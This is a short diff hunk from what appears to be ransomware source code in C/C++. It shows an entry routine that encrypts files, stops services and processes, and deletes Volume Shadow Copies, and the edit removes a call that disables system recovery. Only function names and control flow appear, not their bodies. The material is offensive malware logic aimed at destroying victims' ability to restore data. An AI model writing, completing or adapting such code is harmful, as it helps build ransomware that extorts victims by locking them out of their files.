@@ -905,7 +905,7 @@ void entry() {
         }
 
         
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _mk("SVC"); _kill_recovery(); _mk("REC");
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } _stop_services(); _mk("SVC"); _mk("REC");
         _stop_processes(); _mk("PROC");
         _remove_shadows(); _mk("VSS");
 
